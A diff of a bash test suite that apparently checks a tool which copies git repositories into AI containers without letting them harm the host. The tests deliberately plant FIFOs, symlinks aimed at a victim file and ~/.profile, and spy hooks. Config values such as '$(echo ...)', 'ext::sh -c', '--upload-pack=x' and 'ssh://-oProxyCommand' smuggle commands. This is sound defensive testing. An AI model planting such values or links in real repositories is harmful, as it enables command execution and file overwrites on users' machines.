-is "circles: what lies beside them is there, and nothing twice on one way" "key " "$(cat "$C/.git/git-crypt/a/key") $(find "$C/.git/git-crypt" \( -path '*/x/y*' -o -path '*/y/x*' -o -path '*self*' -o -path '*up*' \) | head -n 3)"
-for f in self b/up loop; do grep -q "^WARNING:.*git-crypt/$f" "$TMP/err" && pass "circles: $f is said" || fail "circles: $f is said: $(said)"; done
-# More links than anybody has: 400, of which 300 are followed. Each takes some processes.
-world too_many; mkdir -p "$O/.git/git-crypt/to"; for (( i = 0; i < 400; i++ )); do ln -s to "$O/.git/git-crypt/$i"; done
-LIMIT=600 make
-is "too_many: 400 links to a folder are followed up to a point, and few lines say so" "0 1 1" "$RC $(( $(find "$C/.git/git-crypt" -mindepth 1 | wc -l) <= 350 )) $(( $(wc -l < "$TMP/err") < 30 ))"
+stands "too_many: 402 links"
+is "too_many: what lies beside them is there, and one line is said" "key keys keys/key 1 1" "$(cat "$C/.git/git-crypt/keys/key") $(cd "$C/.git/git-crypt" && find . -mindepth 1 | LC_ALL=C sort | sed 's,^\./,,' | tr '\n' ' ')$(wc -l < "$TMP/err" | tr -d ' ') $(grep -c ' and 401 more$' "$TMP/err")"
 
 # A pipe in the place of a file, or named by a submodule's settings, and a device.
-world pipes; g "$O" submodule add -q "$TMP/remote/lib0.git" lib; g "$O" commit -qm lib; g "$O" push -q origin main; mkfifo "$TMP/pipe"; mkdir "$O/.git/git-crypt"
-rm -f "${O:?}/.git/index"; for f in .git/index .git/info/attributes .git/git-crypt/pipe .git/modules/lib/packed-refs.x; do mkfifo "$O/$f"; done
-git config --file "$O/.git/modules/lib/config" include.path "$TMP/pipe"; git config --file "$O/.git/modules/lib/config" --add include.path /dev/ptmx
+world pipes; g "$O" submodule add -q "$TMP/remote/lib0.git" lib; g "$O" commit -qm lib; g "$O" push -q origin main; mkfifo "$TMP/pipe"; mkdir -p "$O/.git/git-crypt/keys"
+for f in .git/info/attributes .git/git-crypt/keys/pipe .git/modules/lib/packed-refs.x; do mkfifo "$O/$f"; done
+for f in "$O/.git/config" "$O/.git/modules/lib/config"; do git config --file "$f" include.path "$TMP/pipe"; git config --file "$f" --add include.path /dev/ptmx; done
 make
-# Not by git status: the copy's settings are the original's, and git would wait here too.
-is "pipes: one in .git, and a submodule whose settings include one" "0 HEAD|.|main HEAD|lib|- DONE " "$RC $("$JUDGE" "$C" 2>&1 | tr '\t\n' '| ')"
-[[ "$(said)" == *WARNING:*lib*include* ]] && pass "pipes: that its includes do not count is said" || fail "pipes: that its includes do not count is said: $(said)"
-for f in .git/index info/attributes git-crypt/pipe; do grep -q "^WARNING:.*$f" "$TMP/err" && pass "pipes: $f is said" || fail "pipes: $f is said: $(said)"; done
-is "pipes: none is in the copy" "" "$(find "$C" -type p)"
-( exec 3<>"$TMP/pipe" ) 2>/dev/null          # lets a git go that waits there
+stands "pipes: in .git, and settings here and in a submodule that include one" 'HEAD|.|main' 'HEAD|lib|-'
+for f in info/attributes git-crypt/keys/pipe; do grep -q "^WARNING:.*$f" "$TMP/err" && pass "pipes: $f is said" || fail "pipes: $f is said: $(said)"; done
+is "pipes: none is in the copy" "" "$(find "$C" "$S" -type p)"
+for f in index config HEAD refs/tags/x packed-refs commondir objects/pack/pack-0123456789abcdef0123456789abcdef01234567.pack; do
+  world "pipes_$(( RUNS ))"; rm -f "${O:?}/.git/${f:?}"; mkfifo "$O/.git/$f"
+  LIMIT=30 make
+  refused "pipes: .git/$f" 5 "" ".git/$f"
+done
+world pipe_git; rm -rf "${O:?}/.git"; mkfifo "$O/.git"
+LIMIT=30 make
+refused "pipes: .git itself" 3 not-git ""
 
-# What a message says to run runs in a repository that a container can have written.
-world traps; g "$O" push -q origin main:other; g "$O" fetch -q; printf '#!/bin/sh\necho ssh >> "%s"\nexit 1\n' "$TMP/ran" > "$TMP/bin/ssh-no"; chmod +x "$TMP/bin/ssh-no"; g "$O" config core.sshCommand "$TMP/bin/ssh-no"; g "$O" config core.hooksPath "$O/.git/hooks"; cp "$TMP/bin/spy" "$O/.git/hooks/reference-transaction"; g "$O" config remote.origin.url ssh://git@example.invalid/x.git
-g "$O" push -q "$R" main:master; git -C "$O" -c core.hooksPath=/dev/null update-ref refs/remotes/origin/master origin/main; git -C "$O" -c core.hooksPath=/dev/null symbolic-ref -d refs/remotes/origin/HEAD; rm -f "${TMP:?}/ran" "${O:?}/.git/refs/remotes/origin/HEAD"
-printf 'mine\n' > "$TMP/victim.file"; ln -s "$TMP/victim.file" "$O/.git/refs/remotes/origin/HEAD"
+# The list by which git takes objects from any repository of the host's, put there once the
+# script has looked for it, under the names that a disk takes for its own; and a commit of
+# that repository in the place of the remote's. Of objects/ nothing comes but objects.
+world others_objects; commit_in "$O" secret.txt LEAK; other="$O" theirs="$(git -C "$O" rev-parse HEAD)"
+for f in Alternates alternates ALTERNATES alternate$'\u017f' HTTP-alternates; do
+  world "planted_$(( RUNS ))"; printf '%s\n' "$theirs" > "$O/.git/refs/remotes/origin/main"; mkdir -p "$O/.git/objects/info" "$O/.git/objects/zz" "$TMP/plants"
+  for i in info/commit-graph zz/x pack/x.sh pack/tmp_pack_x AB; do printf 'x\n' > "$O/.git/objects/$i"; done
+  printf '#!/usr/bin/env bash\n[[ "$*" != *" init "* ]] || printf "%%s\\n" "%s/.git/objects" > "%s/.git/objects/info/%s"\nexec "%s" "$@"\n' "$other" "$O" "$f" "$(command -v git)" > "$TMP/plants/git"; chmod +x "$TMP/plants/git"
+  WAS="$PATH" CHANGED_WAS=$CHANGED FAILS_WAS=$fails; PATH="$TMP/plants:$PATH"; make >/dev/null; PATH="$WAS" CHANGED=$CHANGED_WAS fails=$FAILS_WAS      # the stub changed it
+  [[ -e "$O/.git/objects/info/$f" ]] || fail "others_objects: the premise, $f was planted"
+  is "others_objects: $f, planted while the copy is made, brings nothing of another repository" "5 no " "$RC $([[ -e "$C" ]] || echo no) $(leaks | head -n 3)"
+  g "$O" update-ref refs/remotes/origin/main refs/heads/main; rm -f "${O:?}/.git/objects/info/${f:?}"
+  WAS="$PATH" CHANGED_WAS=$CHANGED FAILS_WAS=$fails; PATH="$TMP/plants:$PATH"; make >/dev/null; PATH="$WAS" CHANGED=$CHANGED_WAS fails=$FAILS_WAS
+  is "others_objects: with a commit of its own there is a copy, and nothing in objects/ but objects" "0 " "$RC $(cd "$C/.git/objects" 2>&1 && find . -type f | grep -vE '^\./[0-9a-f]{2}/[0-9a-f]*$|^\./pack/pack-[0-9a-f]*\.[a-z]*$' | head -n 3)$([[ ! -d "$C/.git/objects/zz" && ! -d "$C/.git/objects/AB" ]] || echo zz)"
+done
+
+world linked_info; rm -rf "${O:?}/.git/objects/info"; mkdir "$O/.git/infos"; ln -s ../infos "$O/.git/objects/info"
 make
-refused "traps: the default branch is not known" 1 "" "origin/HEAD is not set"
-advice
+refused "linked_info: objects/info is a link, though into the original" 5 "" "objects/info is a link"
+# What a message says to run runs in a repository that a container can have written.
+world traps; g "$O" push -q origin main:other; g "$O" fetch -q; printf '#!/bin/sh\necho ssh >> "%s"\nexit 1\n' "$TMP/ran" > "$TMP/bin/ssh-no"; chmod +x "$TMP/bin/ssh-no"; printf '#!/bin/sh\nexec git-upload-pack "%s"\n' "$R" > "$TMP/bin/traps-ssh"; chmod +x "$TMP/bin/traps-ssh"; globally core.sshCommand "$TMP/bin/traps-ssh"; g "$O" config core.sshCommand "$TMP/bin/ssh-no"; g "$O" config core.hooksPath "$O/.git/hooks"; cp "$TMP/bin/spy" "$O/.git/hooks/reference-transaction"; g "$O" config remote.origin.url ssh://git@example.invalid/x.git
+g "$O" push -q "$R" main:master; git -C "$O" -c core.hooksPath=/dev/null update-ref refs/remotes/origin/master origin/main; git -C "$O" -c core.hooksPath=/dev/null symbolic-ref -d refs/remotes/origin/HEAD; rm -f "${TMP:?}/ran" "${O:?}/.git/refs/remotes/origin/HEAD"
+make
+refused "traps: the default branch is not known" 5 "" "origin/HEAD is not set"
+# Somebody puts a link there meanwhile.
+printf 'mine\n' > "$TMP/victim.file"; ln -s "$TMP/victim.file" "$O/.git/refs/remotes/origin/HEAD"; advice
 unspied "traps: what the message says to run starts nothing of the repository's"
 is "traps: and writes nothing through a link" "mine" "$(cat "$TMP/victim.file")"
 make
 is "traps: it has set the default branch" "0 main" "$RC $(c branch --show-current)"
-# Where git has to be started there, the warning comes first; and for a way that leads out.
-world trap_links; g "$O" push -q origin main:master; g "$O" fetch -q; g "$O" remote set-head origin -d; mv "$O/.git/refs/remotes/origin" "$O/.git/there"; ln -s ../../there "$O/.git/refs/remotes/origin"
+# Where git has to be started there, the warning comes first.
+world trap_first; g "$O" remote set-head origin -d; g "$O" push -q origin :main; g "$O" remote prune origin
 make
-refused "traps: a link on the way to where it would be written" 1 "" "read those two first. Then, in"
+refused "traps: git itself has to ask the remote" 5 "" "which sends it to another repository. Then, in"
+# Where the address is a plain one, git asks it from elsewhere, by the user's settings: none of the
+# original's counts, a hook that they name neither.
+world trap_asked; g "$O" remote set-head origin -d; g "$O" push -q origin main:trunk main:other; g "$O" fetch -q; g "$O" push -q origin :main; g "$O" remote prune origin; git -C "$R" symbolic-ref HEAD refs/heads/trunk
+printf '#!/bin/sh\necho "$0 $*" >> "%s"\nexit 1\n' "$TMP/ran" > "$TMP/bin/spies"; printf '#!/bin/sh\nexec git-upload-pack "%s"\n' "$R" > "$TMP/bin/their-ssh"; chmod +x "$TMP/bin/spies" "$TMP/bin/their-ssh"; globally core.sshCommand "$TMP/bin/their-ssh"
+for f in core.sshCommand core.fsmonitor core.pager remote.origin.uploadpack hook.x.command credential.helper; do g "$O" config "$f" "$TMP/bin/spies"; done; g "$O" config hook.x.event reference-transaction; g "$O" config extensions.worktreeConfig true; git config --file "$O/.git/config.worktree" core.sshCommand "$TMP/bin/spies"
+git config --file "$O/.git/config" remote.origin.url "git@example.invalid:it's/x y.git"; rm -f "${TMP:?}/ran"
+make
+refused "traps: the remote is asked from elsewhere" 5 "" "This asks example.invalid for it, by your own settings alone"
+advice; unspied "traps: and nothing runs that the original names"
+make
+is "traps: then the default branch is known" "0 trunk" "$RC $(c branch --show-current)"
+# A fetch goes on into the submodules, whose settings lie elsewhere than where the message says to
+# look, and afterwards it tidies up. The remote has a commit that names one the submodule lacks.
+printf '#!/bin/sh\necho "$0 $*" >> "%s"\nexit 1\n' "$TMP/ran" > "$TMP/bin/spies"; chmod +x "$TMP/bin/spies"
+world trap_submodule; g "$O" submodule add -q "$TMP/remote/lib0.git" lib; g "$O" commit -qm lib; g "$O" push -q origin main; clone "$R" "$TMP/ahead_of_trap"; g "$TMP/ahead_of_trap" submodule update -q --init; commit_in "$TMP/ahead_of_trap/lib" new.txt; g "$TMP/ahead_of_trap/lib" push -q origin HEAD:refs/heads/ahead; g "$TMP/ahead_of_trap" commit -qam ahead; g "$TMP/ahead_of_trap" push -q origin main
+f="$O/.git/modules/lib/config"; git config --file "$f" core.sshCommand "$TMP/bin/spies"; git config --file "$f" core.fsmonitor "$TMP/bin/spies"; git config --file "$f" core.hooksPath "$O/.git/modules/lib/hooks"; git config --file "$f" remote.origin.url ssh://git@example.invalid/x.git; git config --file "$f" remote.origin.uploadpack "$TMP/bin/spies"
+mkdir -p "$O/.git/modules/lib/hooks"; for f in reference-transaction post-index-change pre-auto-gc; do cp "$TMP/bin/spies" "$O/.git/modules/lib/hooks/$f"; done
+g "$O" update-ref -d refs/remotes/origin/main; g "$O" remote set-head origin -d; g "$O" config gc.auto 1; g "$O" config fetch.writeCommitGraph true; rm -f "${TMP:?}/ran"
+make
+advice; unspied "traps: a fetch that the message says to run does not go into submodules"
+is "traps: and brings what is lacking" "$(git -C "$TMP/ahead_of_trap" rev-parse HEAD)" "$(git -C "$O" rev-parse origin/main 2>&1)"
+# Where a branch or tag names what is not there, a command says which.
+world object_gone; g "$O" tag -am x gone; i="$(git -C "$O" rev-parse gone)"; rm -f "${O:?}/.git/objects/${i:0:2}/${i:2}"; git config --file "$O/.git/config" core.fsmonitor "$TMP/bin/spy"; git config --file "$O/.git/config" extensions.worktreeConfig true; git config --file "$O/.git/config.worktree" core.hooksPath "$O"
+make
+refused "object_gone: a tag whose object is missing" 5 "" " fsck --connectivity-only"
+( cd "$O" && bash -c "$(sed -n 's/^  //p' "$TMP/err" | tail -n 1)" ) >"$TMP/g.out" 2>&1; unspied "object_gone: what the message says to run starts nothing of the repository's"
+is "object_gone: and names it" 1 "$(grep -c "$i" "$TMP/g.out" | sed 's/^[1-9].*/1/')"
 # .git that leads elsewhere: first of all what to do if it is not the user's.
 world trap_git; mv "$O/.git" "$OUTSIDE/trap.git"; ln -s "$OUTSIDE/trap.git" "$O/.git"
 make
-refused "traps: .git as a link" 1 "" "If you did not set this up, remove $(p_realdir "$O")/.git, and nothing else. Only if"
+refused "traps: .git as a link" 5 "" "If you did not set this up, remove $(p_realdir "$O")/.git, and nothing else: that is the link alone, and what it names stays. Only if"
 rm -f "${O:?}/.git"; printf 'gitdir: %s\n' "$OUTSIDE/trap.git" > "$O/.git"
 make
-refused "traps: .git as a file" 1 "" "If you did not set this up, remove $(p_realdir "$O")/.git, and nothing else. Only if"
+refused "traps: .git as a file" 5 "" "If you did not set this up, remove $(p_realdir "$O")/.git, and nothing else: that is a file of one line, and what it names stays. Only if"
 rm -f "${O:?}/.git"; mkdir "$O/g"; printf 'gitdir: g\n' > "$O/.git"; cp "$OUTSIDE/trap.git/HEAD" "$O/g/"; printf '%s\n' "$OUTSIDE/trap.git" > "$O/g/commondir"
 make
-refused "traps: a commondir" 1 "" "If you did not set this up, remove $(p_realdir "$O")/.git, and nothing else. Only if"
+refused "traps: a commondir" 5 "" "If you did not set this up, remove $(p_realdir "$O")/.git, and nothing else: that is a file of one line, and what it names stays. Only if"
 # The NOTE shows what it says to read, on one line.
 world shown; commit_in "$O" .gitattributes '*.up filter=up'; commit_in "$O" b.up small; g "$O" push -q origin main; g "$O" config filter.up.smudge $'tr a-z A-Z; echo\e[2K\nsecond'
 make
-is "shown: the text of a filter that did not run is in the NOTE, without what a terminal obeys" "1 1" "$(grep -c '^NOTE: the filter up did not run.*: tr a-z A-Z; echo?\[2K?second\. Read that first' "$TMP/err") $(wc -l < "$TMP/err" | tr -d ' ')"
+is "shown: the text of a filter that did not run is in the NOTE, without what a terminal obeys" "1 1" "$(grep -c '^NOTE: the filter up did not run.*: "tr a-z A-Z; echo?\[2K?second"\. Read that first' "$TMP/err") $(wc -l < "$TMP/err" | tr -d ' ')"
 
 # A submodule's name is a path in .git/modules, and the branch chooses it. One that leads
 # through what another submodule has there, its hooks for one, with a link among them, would
@@ -1232,13 +1538,190 @@ for f in 'a|a/hooks/lib' 'a/hooks/lib|a' 'a|a//hooks/lib' 'a|a/./hooks/lib' 'a|A
   names_into "names_$(( RUNS ))" "${f%|*}" "${f#*|}" hooks/lib
   make
   is "names_into: $f: nothing outside is touched" "theirs theirs ./config ./objects ./objects/x" "$(cat "$OUTSIDE/names/config" "$OUTSIDE/names/objects/x" 2>&1 | tr '\n' ' ')$(cd "$OUTSIDE/names" && find . -mindepth 1 | LC_ALL=C sort | tr '\n' ' ' | sed 's/ $//')"
-  is "names_into: $f: there is a copy, and what is not in it is said" "0 1" "$RC $(grep -c '^WARNING: the submodule two is not in the copy' "$TMP/err")"
+  is "names_into: $f: there is a copy, and what is not in it is said" "0 1" "$RC $(grep -c '^WARNING: submodules are not in the copy whose name is not plain.*: \(one\|two\)$' "$TMP/err")"
   mv "$OUTSIDE/names" "$OUTSIDE/names.$RUNS"
 done
-# The hooks come all the same, with the links among them, in a submodule too.
-world module_hooks; g "$O" submodule add -q "$TMP/remote/lib0.git" lib; g "$O" commit -qm lib; g "$O" push -q origin main; for f in .git .git/modules/lib; do printf '#!/bin/sh\n' > "$O/$f/hooks/pre-push"; ln -s pre-push "$O/$f/hooks/pre-commit"; done
+# A folder that is there where the second would have its own, with a link in it: the settings
+# that a container has written would go through that, and the user's shell reads them.
+world names_profile; for f in one two; do clone "$TMP/remote/lib0.git" "$O/$f"; g "$O" update-index --add --cacheinfo "160000,$(git -C "$O/$f" rev-parse HEAD),$f"; done; mkdir -p "$O/.git/modules"
+for f in one:a two:a/hooks/lib; do git config --file "$O/.gitmodules" "submodule.${f#*:}.path" "${f%:*}"; git config --file "$O/.gitmodules" "submodule.${f#*:}.url" "$TMP/remote/lib0.git"; g "$O" config "submodule.${f#*:}.url" "$TMP/remote/lib0.git"; done
+mv "$O/one/.git" "$O/.git/modules/a"; mkdir -p "$O/.git/modules/a/hooks"; mv "$O/two/.git" "$O/.git/modules/a/hooks/lib"; g "$O" add .gitmodules; g "$O" commit -qm two; g "$O" push -q origin main
+printf 'mine\n' > "$HOME/.profile"; mv "$O/.git/modules/a/hooks/lib/config" "$O/.git/modules/a/hooks/lib/config.was"; ln -s "$HOME/.profile" "$O/.git/modules/a/hooks/lib/config"
+for f in link file; do
+  [[ "$f" == link ]] || { rm -f "${O:?}/.git/modules/a/hooks/lib/config"; mv "$O/.git/modules/a/hooks/lib/config.was" "$O/.git/modules/a/hooks/lib/config"; }
+  make
+  stands "names_into: a git directory among another's hooks, its settings a $f" 'HEAD|.|main' 'HEAD|one|-'
+  # The link is one among the other's hooks as well.
+  is "names_into: which is said, and nobody's file is written to" "$([[ "$f" == link ]] && echo 3 || echo 2) 1 1 mine" "$(wc -l < "$TMP/err" | tr -d ' ') $(grep -c "^WARNING: not among the container's hooks, since git on the host would have taken a folder there for a repository: " "$TMP/err") $(grep -c '^WARNING: submodules are not in the copy whose name is not plain.*: two$' "$TMP/err") $(cat "$HOME/.profile")"
+done; rm -f "${HOME:?}/.profile"
+# The hooks come all the same for a container, in a submodule too, but no links among them.
+world module_hooks; g "$O" submodule add -q "$TMP/remote/lib0.git" lib; g "$O" commit -qm lib; g "$O" push -q origin main; for f in .git .git/modules/lib; do printf '#!/bin/sh\n' > "$O/$f/hooks/pre-push"; ln -s pre-push "$O/$f/hooks/pre-commit"; mkdir "$O/$f/hooks/more"; printf 'x\n' > "$O/$f/hooks/more/x"; ln -s "$O/a.txt" "$O/$f/hooks/more/y"; done
 make
-is "names_into: hooks come, here and in a submodule" "0 pre-push pre-push yes yes" "$RC $(readlink "$C/.git/hooks/pre-commit") $(readlink "$C/.git/modules/lib/hooks/pre-commit") $([[ -f "$C/.git/hooks/pre-push" ]] && echo yes) $([[ -f "$C/.git/modules/lib/hooks/pre-push" ]] && echo yes)"
+is "names_into: hooks come, here and in a submodule, and no links" "0 0 more/x pre-push" "$RC $(find "$C/.git" "$S" -type l | wc -l | tr -d ' ') $(cd "$S/hooks" && find . "$S/modules/lib/hooks" -type f ! -name '*.sample' | sed 's,^.*/hooks/,,; s,^\./,,' | LC_ALL=C sort -u | tr '\n' ' ' | sed 's/ $//')"
+is "names_into: which hook does not run is said" 1 "$(grep -c '^WARNING: hooks that are links do not run.*: \(more/y\|pre-commit\) and 3 more$' "$TMP/err")"
+# For a repository on this machine git runs the hooks there, for a push from the copy too. There
+# can be one among the branch's files, or in any folder that containers share, and an address
+# that leads to it, by the path or by a remote's name, which git takes for a path where no
+# address is known. So the copy's own settings have none on this machine, origin's neither.
+world pushes; for f in tools/srv up gone; do mkdir -p "$O/$f"/{objects,refs,hooks}; printf 'ref: refs/heads/main\n' > "$O/$f/HEAD"; printf '[core]\n\tbare = true\n\trepositoryformatversion = 0\n' > "$O/$f/config"; : > "$O/$f/objects/keep"; : > "$O/$f/refs/keep"; cp "$TMP/bin/spy" "$O/$f/hooks/pre-receive"; chmod 755 "$O/$f/hooks/pre-receive"; done
+g "$O" add -f .; g "$O" commit -qm servers; g "$O" push -q origin main; cp "$O/.git/config" "$TMP/pushes.config"; cp -Rp "$O/tools/srv" "$TMP/shared.git"
+pushed() {  # <remote>…: commits in the copy as an editor would, and pushes
+  local r; rm -f "${TMP:?}/ran"; printf 'x\n' >> "$C/a.txt"
+  ( export GIT_CONFIG_GLOBAL=/dev/null; git -C "$C" commit -qam x; git -C "$C" push -q; for r in "$@"; do git -C "$C" push -q "$r" "HEAD:refs/heads/x$RUNS"; done ) >/dev/null 2>&1
+}
+for f in ./tools/srv "$O/tools/srv" "file://$O/tools/srv" "$TMP/shared.git"; do for i in url pushurl; do
+  cp "$TMP/pushes.config" "$O/.git/config"; g "$O" config "remote.origin.$i" "$f"; g "$O" config remote.up.url "$f"; g "$O" config remote.gone.fetch '+refs/heads/*:refs/remotes/gone/*'
+  make; pushed origin up gone
+  unspied "pushes: ${f/"$TMP"/…} as origin's $i: a push from the copy on the host runs nothing"
+  is "pushes: which is said, and a container has the address" "0 1 $f" "$RC $(grep -c ": remote\.[a-z]*\.[a-z]* and [12] more$" "$TMP/push") $(s "remote.origin.$i")"
+done; done
+mounted; pushed; is "pushes: the premise, such an address runs one" 1 "$([[ -s "$TMP/ran" ]] && echo 1)"; rm -f "${TMP:?}/ran"
+cp "$TMP/pushes.config" "$O/.git/config"; make; mounted; printf 'x\n' >> "$C/a.txt"; g "$C" commit -qam x; g "$C" push -q
+is "pushes: from a container a push reaches origin" "$(c rev-parse HEAD)" "$(git -C "$R" rev-parse main)"
+g "$O" config remote.origin.url https://example.invalid/x.git; g "$O" config remote.origin.pushurl git@example.invalid:x.git
+make
+is "pushes: addresses of another machine are there, and nothing is said" "0 https://example.invalid/x.git git@example.invalid:x.git " "$RC $(c remote get-url origin) $(c remote get-url --push origin) $(grep -v '^WARNING: the branch, as it is on this machine, has folders' "$TMP/err")$(cat "$TMP/push")"
+g "$O" config remote.origin.pushurl git@other.invalid:x.git
+make
+is "pushes: that they go to another one than fetches come from is said" 1 "$(grep -c '^WARNING: pushes from the copy go to another place.*: remote\.origin\.pushurl$' "$TMP/err")"
+# A setting that names no program can still make an ordinary push delete a branch, or a fetch
+# write over the user's own.
+g "$O" config remote.origin.url https://example.invalid/x.git; g "$O" config --unset remote.origin.pushurl; cp "$O/.git/config" "$TMP/pushes.config"
+for f in 'push :refs/heads/release' 'push +refs/heads/*:refs/heads/*' 'fetch +refs/heads/*:refs/heads/*' 'fetch +refs/heads/dev:refs/heads/dev' 'fetch +refs/heads/*:refs/remotes/other/*' 'fetch refs/tags/*:refs/tags/*' 'mirror true' 'prune true' 'tagOpt --tags' 'followRemoteHEAD always'; do
+  cp "$TMP/pushes.config" "$O/.git/config"; git config --file "$O/.git/config" --add "remote.origin.${f%% *}" "${f#* }"
+  make
+  is "pushes: not in the copy's own settings, and said: remote.origin.$f" "0 +refs/heads/*:refs/remotes/origin/*  1 1" "$RC $(git config --file "$C/.git/config" --get-all remote.origin.fetch) $(git config --file "$C/.git/config" --get-regexp '^remote\.origin\.(push|mirror|prune|tagopt|followremotehead)$') $(grep -ci "^WARNING: git on the host fetches and pushes in the copy by its plain rules; the container has the original's: remote\.origin\.${f%% *}$" "$TMP/err") $(s --get-all "remote.origin.${f%% *}" | grep -cxF -e "${f#* }")"
+done
+cp "$TMP/pushes.config" "$O/.git/config"; git config --file "$O/.git/config" remote.origin.fetch '+refs/heads/main:refs/remotes/origin/main'; for f in push.default remote.pushDefault branch.main.pushRemote branch.main.rebase pull.rebase fetch.prune merge.ff rerere.enabled gc.auto submodule.lib.url core.safecrlf core.logAllRefUpdates; do git config --file "$O/.git/config" "$f" x; done
+make
+is "pushes: one branch alone is fetched as before, and nothing else that git would go by is there" "0 branch.main.merge branch.main.remote core.repositoryformatversion remote.origin.fetch remote.origin.url" "$RC $(keys "$C/.git/config" | sed 's/=.*//' | grep -v '^core\.\(bare\|filemode\|ignorecase\|precomposeunicode\|symlinks\)$' | tr '\n' ' ' | sed 's/ $//')"
+# Each form of an address, and what comes of it: the machine it leads to, or no.
+while IFS='|' read -r want f; do
+  got="$(bash -c "$(sed -n '/^address() {/,/^}/p; /^own_names() {/,/^}/p' "$SCRIPT")"' ; CALLED_SO=""; own_names; if address "$1"; then printf "%s" "$MACHINE"; else printf no; fi' x "$f")"
+  is "address: ${f/"$TMP"/…}" "$want" "$got"
+done <<FORMS
+github.com|https://github.com/a/b.git
+host.example|http://user:to%40ken@host.example:8080/x
+github.com|https://GitHub.com/a/b.git
+host|git://host/x
+host|ssh://git@host:2222/x
+github.com|git@github.com:a/b.git
+github.com|github.com:a/b
+host|git@host:my repo
+c|C:/x
+1.2.3.4|git@1.2.3.4:x
+192.168.0.10|ssh://192.168.0.10/x
+xn--bcher-kva.example|git@xn--bcher-kva.example:x
+no|git+ssh://git@host/x
+no|git@[2001:db8::1]:x
+no|ssh://[2001:db8::1]/x
+no|https://[2001:db8::1]/x
+no|git@localhost:x
+no|localhost:x
+no|http://localhost:3000/a.git
+no|ssh://git@127.0.0.1:2222/x
+no|LOCALHOST:x
+no|LOCALHOST.:x
+no|localhost..:x
+no|me.localhost:x
+no|localhost.localdomain:x
+no|localhost4:x
+no|localhost6:x
+no|ip6-localhost:x
+no|ip6-loopback:x
+no|kubernetes.docker.internal:x
+no|host.containers.internal:x
+no|${HOSTNAME%%.*}:x
+no|${HOSTNAME%%.*}.local:x
+no|git@${HOSTNAME%%.*}.example.com:x
+no|$(uname -n):x
+no|[::1]:x
+no|[localhost]:x
+no|[localhost:22]:x
+no|me@[localhost]:x
+no|[git@localhost]:x
+no|[me@localhost:22]:x
+no|[127.0.0.1]:x
+no|ssh://[localhost]/x
+no|ssh://[git@localhost]:22/x
+no|ssh://%6cocalhost/x
+no|ssh://loc%61lhost/x
+no|ssh://me@%31%32%37.0.0.1/x
+no|ssh://localhost%2f/x
+no|ssh://%2doProxyCommand=x/y
+no|git@[0:0:0:0:0:0:0:1]:x
+no|[::0:1]:x
+no|ssh://[0::1]/x
+no|ssh://[::0001]/x
+no|[::1%lo0]:x
+no|ssh://0177.0.0.1/x
+no|0177.1:x
+no|127.1:x
+no|2130706433:x
+no|0x7f.1:x
+no|1.0x7f:x
+no|1.2.3:x
+no|1.2.3.256:x
+no|1.2.3.04:x
+no|0.0.0.0:x
+no|a@b@localhost:x
+no|a@localhost@host:x
+no|https://host#@localhost/x
+no|https://localhost#@host/x
+no|http://localhost?@host/x
+no|host\\x:y
+host|host:22x@localhost
+no|ssh://host:22x/y
+no|ssh://host:/y
+no|.host:x
+no|host-:x
+no|a.-b:x
+no|ho_st:x
+no|host:-x
+no|host:
+no|-u@host:x
+no|hg::/x/y
+no|codecommit::eu://x
+no|ext::sh -c x
+no|EXT::sh -c x
+no|fd::17
+no|host::x
+no|a.b-c+d::x
+no|HTTPS://h/x
+no|Ssh://h/x
+no|FILE:///x
+no|ftp://h/x
+no|foo://h/x
+no|file:///x
+no|file://h/x
+no|$R
+no|/x/a:b.git
+no|ssh://-oProxyCommand=x/y
+no|-h:x
+no|https:///x
+no|:x
+no| host:x
+no|origin
+no|tools/srv
+no|./tools/srv
+no|../x.git
+no|~/x
+no|./a:b
+no|a/b:c
+no|
+FORMS
+
+# Everything that stands in the settings the host reads is of a kind of its own, and nothing in
+# it means more to a shell, should it ever be read by one.
+world typed; bad='$(echo x >> "'"$TMP/ran"'")'; commit_in "$O" b.txt; g "$O" push -q origin main; rm -f "${TMP:?}/ran"; i=0
+for k in core.sparseCheckout core.sparseCheckoutCone core.autocrlf core.eol core.safecrlf core.longpaths core.logAllRefUpdates user.name user.email user.useConfigOnly workflows.sessionBranch remote.origin.pushurl remote.origin.promisor remote.origin.partialCloneFilter remote.up.url remote.up.fetch lfs.repositoryformatversion submodule.x.url submodule.x.active "remote.$bad.url" "submodule.\`id\`.url"; do
+  git config --file "$O/.git/config" "$k" "$bad"; git config --file "$O/.git/config" "remote.x$(( ++i )).url" 'EXT::sh -c x'
+done; git config --file "$O/.git/config" remote.semi.url 'a;b'; git config --file "$O/.git/config" remote.two.url $'a\nb'; git config --file "$O/.git/config" remote.dash.url '--upload-pack=x'; git config --file "$O/.git/config" "remote.$bad.pushurl" https://example.invalid/x; git config --file "$O/.git/config" 'submodule.`id`.active' true; git config --file "$O/.git/config" core.longPaths maybe; git config --file "$O/.git/config" core.autocrlf lf
+make
+stands "typed: settings with a text for a shell in them"
+is "typed: the copy has none of them" "$(printf '%s\n' core.repositoryformatversion=0 'remote.origin.fetch=+refs/heads/*:refs/remotes/origin/*' branch.main.remote=origin branch.main.merge=refs/heads/main | LC_ALL=C sort)" "$(keys "$C/.git/config" | grep -v '^core\.\(bare\|filemode\|ignorecase\|precomposeunicode\|symlinks\)=\|=file:///nonexistent/ai-containers$')"
+( cd "$TMP" && bash "$C/.git/config"; sh "$C/.git/config" ) >/dev/null 2>&1 </dev/null; unspied "typed: nor does it run anything that a shell makes of the file"
+is "typed: a container has them" "$bad" "$(s core.sparseCheckout)"
 
 # The branch has a link or a file in the place of an ignored folder: the mode of that is for
 # neither, and least of all for what a link leads to. Folders that all may write to, and ones
@@ -1253,21 +1736,358 @@ is "modes_through: what the links lead to has its modes" "700 700 700 700 700 70
 is "modes_through: the files are as git has them" "main main 644 644" "$(cat "$C/file_open" "$C/file_closed" | tr '\n' ' ')$(p_stat_mode "$C/file_open") $(p_stat_mode "$C/file_closed")"
 chmod 755 "$O"/{closed,deep/way,file_closed}{,/sub,/sub/x}
 
-# An ignored folder that nobody may write to, with a file of the branch in it.
-world closed_folder; printf '/dist/\n' >> "$O/.gitignore"; g "$O" add .gitignore; for f in dist/keep.txt dist/deep/keep.txt; do commit_in "$O" "$f" main; done; g "$O" push -q origin main; g "$O" checkout -qb feat/x; g "$O" rm -rq --cached dist; g "$O" commit -qm less
-for f in dist/keep.txt dist/deep/keep.txt dist/deep/other; do printf 'mine\n' > "$O/$f"; done; chmod 500 "$O/dist/deep"; chmod 555 "$O/dist"
+# An ignored folder that nobody may write to, and beside it one with a file of the branch in it.
